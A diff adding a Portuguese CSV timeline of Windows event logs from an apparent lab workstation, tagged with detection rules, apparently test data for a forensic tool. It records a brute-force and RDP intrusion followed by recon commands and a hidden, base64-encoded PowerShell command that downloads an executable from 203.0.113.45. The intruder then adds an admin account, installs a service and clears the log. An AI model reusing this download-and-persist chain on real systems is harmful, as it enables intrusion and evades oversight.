@@ -1,0 +1,56 @@
+﻿momento_utc;momento_local;evento;canal;record_id;computador;resumo;regras;origem
+2026-11-20 11:01:40;20/11/2026 08:01:40;4625;Security;48210;WS-FIN-07.lab.local;Falha de logon para ana.ribeiro de 127.0.0.1 (senha incorreta);;Security.xml
+2026-11-20 11:02:05;20/11/2026 08:02:05;4624;Security;48211;WS-FIN-07.lab.local;Logon com sucesso de ana.ribeiro (tipo 2: interativo (console)) de 127.0.0.1;;Security.xml
+2026-11-20 11:05:31;20/11/2026 08:05:31;4688;Security;48212;WS-FIN-07.lab.local;"ana.ribeiro executou: ""C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE"" ""C:\Users\ana.ribeiro\Documents\fechamento_novembro.xlsx""";;Security.xml
+2026-11-20 13:47:10;20/11/2026 10:47:10;4688;Security;48213;WS-FIN-07.lab.local;"ana.ribeiro executou: ""C:\Program Files\Google\Chrome\Application\chrome.exe""";;Security.xml
+2026-11-20 15:20:44;20/11/2026 12:20:44;7045;System;9120;WS-FIN-07.lab.local;"Serviço instalado: PDFReaderUpdate -> ""C:\Program Files\PDFReader\updater.exe"" /service";R07;System.xml
+2026-11-20 21:04:12;20/11/2026 18:04:12;4634;Security;48214;WS-FIN-07.lab.local;Logoff de ana.ribeiro;;Security.xml
+2026-11-21 02:10:03;20/11/2026 23:10:03;4625;Security;48215;WS-FIN-07.lab.local;Falha de logon para administrador de 203.0.113.45 (senha incorreta);R01;Security.xml
+2026-11-21 02:10:08;20/11/2026 23:10:08;4625;Security;48216;WS-FIN-07.lab.local;Falha de logon para admin de 203.0.113.45 (usuário inexistente);R01;Security.xml
+2026-11-21 02:10:10;20/11/2026 23:10:10;4625;Security;48217;WS-FIN-07.lab.local;Falha de logon para suporte de 203.0.113.45 (senha incorreta);R01;Security.xml
+2026-11-21 02:10:15;20/11/2026 23:10:15;4625;Security;48218;WS-FIN-07.lab.local;Falha de logon para financeiro de 203.0.113.45 (usuário inexistente);R01;Security.xml
+2026-11-21 02:10:20;20/11/2026 23:10:20;4625;Security;48219;WS-FIN-07.lab.local;Falha de logon para backup de 203.0.113.45 (usuário inexistente);R01;Security.xml
+2026-11-21 02:10:24;20/11/2026 23:10:24;4625;Security;48220;WS-FIN-07.lab.local;Falha de logon para administrador de 203.0.113.45 (senha incorreta);R01;Security.xml
+2026-11-21 02:10:28;20/11/2026 23:10:28;4625;Security;48221;WS-FIN-07.lab.local;Falha de logon para admin de 203.0.113.45 (usuário inexistente);R01;Security.xml
+2026-11-21 02:10:32;20/11/2026 23:10:32;4625;Security;48222;WS-FIN-07.lab.local;Falha de logon para suporte de 203.0.113.45 (senha incorreta);R01;Security.xml
+2026-11-21 02:10:37;20/11/2026 23:10:37;4625;Security;48223;WS-FIN-07.lab.local;Falha de logon para financeiro de 203.0.113.45 (usuário inexistente);R01;Security.xml
+2026-11-21 02:10:43;20/11/2026 23:10:43;4625;Security;48224;WS-FIN-07.lab.local;Falha de logon para backup de 203.0.113.45 (usuário inexistente);R01;Security.xml
+2026-11-21 02:10:49;20/11/2026 23:10:49;4625;Security;48225;WS-FIN-07.lab.local;Falha de logon para administrador de 203.0.113.45 (senha incorreta);R01;Security.xml
+2026-11-21 02:10:52;20/11/2026 23:10:52;4625;Security;48226;WS-FIN-07.lab.local;Falha de logon para admin de 203.0.113.45 (usuário inexistente);R01;Security.xml
+2026-11-21 02:10:55;20/11/2026 23:10:55;4625;Security;48227;WS-FIN-07.lab.local;Falha de logon para suporte de 203.0.113.45 (senha incorreta);R01;Security.xml
+2026-11-21 02:10:59;20/11/2026 23:10:59;4625;Security;48228;WS-FIN-07.lab.local;Falha de logon para financeiro de 203.0.113.45 (usuário inexistente);R01;Security.xml
+2026-11-21 02:11:04;20/11/2026 23:11:04;4625;Security;48229;WS-FIN-07.lab.local;Falha de logon para backup de 203.0.113.45 (usuário inexistente);R01;Security.xml
+2026-11-21 02:11:08;20/11/2026 23:11:08;4625;Security;48230;WS-FIN-07.lab.local;Falha de logon para administrador de 203.0.113.45 (senha incorreta);R01;Security.xml
+2026-11-21 02:11:10;20/11/2026 23:11:10;4625;Security;48231;WS-FIN-07.lab.local;Falha de logon para admin de 203.0.113.45 (usuário inexistente);R01;Security.xml
+2026-11-21 02:11:15;20/11/2026 23:11:15;4625;Security;48232;WS-FIN-07.lab.local;Falha de logon para suporte de 203.0.113.45 (senha incorreta);R01;Security.xml
+2026-11-21 02:11:21;20/11/2026 23:11:21;4625;Security;48233;WS-FIN-07.lab.local;Falha de logon para financeiro de 203.0.113.45 (usuário inexistente);R01;Security.xml
+2026-11-21 02:11:26;20/11/2026 23:11:26;4625;Security;48234;WS-FIN-07.lab.local;Falha de logon para backup de 203.0.113.45 (usuário inexistente);R01;Security.xml
+2026-11-21 02:11:31;20/11/2026 23:11:31;4625;Security;48235;WS-FIN-07.lab.local;Falha de logon para administrador de 203.0.113.45 (senha incorreta);R01;Security.xml
+2026-11-21 02:11:35;20/11/2026 23:11:35;4625;Security;48236;WS-FIN-07.lab.local;Falha de logon para admin de 203.0.113.45 (usuário inexistente);R01;Security.xml
+2026-11-21 02:11:39;20/11/2026 23:11:39;4625;Security;48237;WS-FIN-07.lab.local;Falha de logon para suporte de 203.0.113.45 (senha incorreta);R01;Security.xml
+2026-11-21 02:11:43;20/11/2026 23:11:43;4625;Security;48238;WS-FIN-07.lab.local;Falha de logon para financeiro de 203.0.113.45 (usuário inexistente);R01;Security.xml
+2026-11-21 02:11:46;20/11/2026 23:11:46;4625;Security;48239;WS-FIN-07.lab.local;Falha de logon para backup de 203.0.113.45 (usuário inexistente);R01;Security.xml
+2026-11-21 02:11:49;20/11/2026 23:11:49;4625;Security;48240;WS-FIN-07.lab.local;Falha de logon para suporte de 203.0.113.45 (senha incorreta);R01;Security.xml
+2026-11-21 02:11:53;20/11/2026 23:11:53;4625;Security;48241;WS-FIN-07.lab.local;Falha de logon para suporte de 203.0.113.45 (senha incorreta);R01;Security.xml
+2026-11-21 02:11:57;20/11/2026 23:11:57;4625;Security;48242;WS-FIN-07.lab.local;Falha de logon para suporte de 203.0.113.45 (senha incorreta);R01;Security.xml
+2026-11-21 02:12:01;20/11/2026 23:12:01;4625;Security;48243;WS-FIN-07.lab.local;Falha de logon para suporte de 203.0.113.45 (senha incorreta);R01;Security.xml
+2026-11-21 02:12:05;20/11/2026 23:12:05;4625;Security;48244;WS-FIN-07.lab.local;Falha de logon para suporte de 203.0.113.45 (senha incorreta);R01;Security.xml
+2026-11-21 02:12:08;20/11/2026 23:12:08;4625;Security;48245;WS-FIN-07.lab.local;Falha de logon para suporte de 203.0.113.45 (senha incorreta);R01;Security.xml
+2026-11-21 02:12:13;20/11/2026 23:12:13;4625;Security;48246;WS-FIN-07.lab.local;Falha de logon para suporte de 203.0.113.45 (senha incorreta);R01;Security.xml
+2026-11-21 02:12:15;20/11/2026 23:12:15;4625;Security;48247;WS-FIN-07.lab.local;Falha de logon para suporte de 203.0.113.45 (senha incorreta);R01;Security.xml
+2026-11-21 02:12:19;20/11/2026 23:12:19;4625;Security;48248;WS-FIN-07.lab.local;Falha de logon para suporte de 203.0.113.45 (senha incorreta);R01;Security.xml
+2026-11-21 02:12:32;20/11/2026 23:12:32;4624;Security;48249;WS-FIN-07.lab.local;Logon com sucesso de suporte (tipo 10: remoto interativo (RDP)) de 203.0.113.45;R02;Security.xml
+2026-11-21 02:12:32;20/11/2026 23:12:32;4672;Security;48250;WS-FIN-07.lab.local;Privilégios especiais atribuídos ao logon de suporte;;Security.xml
+2026-11-21 02:16:12;20/11/2026 23:16:12;4688;Security;48251;WS-FIN-07.lab.local;"suporte executou: ""C:\Windows\system32\cmd.exe""";;Security.xml
+2026-11-21 02:16:30;20/11/2026 23:16:30;4688;Security;48252;WS-FIN-07.lab.local;suporte executou: whoami /all;R03;Security.xml
+2026-11-21 02:16:41;20/11/2026 23:16:41;4688;Security;48253;WS-FIN-07.lab.local;suporte executou: net user;R03;Security.xml
+2026-11-21 02:16:55;20/11/2026 23:16:55;4688;Security;48254;WS-FIN-07.lab.local;suporte executou: net localgroup administradores;R03;Security.xml
+2026-11-21 02:17:20;20/11/2026 23:17:20;4688;Security;48255;WS-FIN-07.lab.local;suporte executou: ipconfig /all;R03;Security.xml
+2026-11-21 02:17:48;20/11/2026 23:17:48;4688;Security;48256;WS-FIN-07.lab.local;suporte executou: systeminfo;R03;Security.xml
+2026-11-21 02:19:05;20/11/2026 23:19:05;4688;Security;48257;WS-FIN-07.lab.local;suporte executou: powershell.exe -NoP -W Hidden -enc SQBuAHYAbwBrAGUALQBXAGUAYgBSAGUAcQB1AGUAcwB0ACAALQBVAHIAaQAgAGgAdAB0AHAAOgAvAC8AMgAwADMALgAwAC4AMQAxADMALgA0ADUALwB1AC4AZQB4AGUAIAAtAE8AdQB0AEYAaQBsAGUAIABDADoAXABQAHIAbwBnAHIAYQBtAEQAYQB0AGEAXAB1AC4AZQB4AGUA;R04;Security.xml
+2026-11-21 02:20:10;20/11/2026 23:20:10;4720;Security;48258;WS-FIN-07.lab.local;suporte criou a conta svc_backup;R05;Security.xml
+2026-11-21 02:20:11;20/11/2026 23:20:11;4722;Security;48259;WS-FIN-07.lab.local;Evento 4722 (Microsoft-Windows-Security-Auditing);;Security.xml
+2026-11-21 02:20:30;20/11/2026 23:20:30;4732;Security;48260;WS-FIN-07.lab.local;suporte adicionou S-1-5-21-3623811015-3361044348-30300820-1012 ao grupo Administradores;R06;Security.xml
+2026-11-21 02:22:40;20/11/2026 23:22:40;7045;System;9121;WS-FIN-07.lab.local;Serviço instalado: WinUpdateSvc -> C:\ProgramData\u.exe;R07;System.xml
+2026-11-21 02:24:55;20/11/2026 23:24:55;1102;Security;48261;WS-FIN-07.lab.local;Log Security apagado por suporte;R08;Security.xml
+2026-11-21 02:25:31;20/11/2026 23:25:31;4634;Security;48262;WS-FIN-07.lab.local;Logoff de suporte;;Security.xml
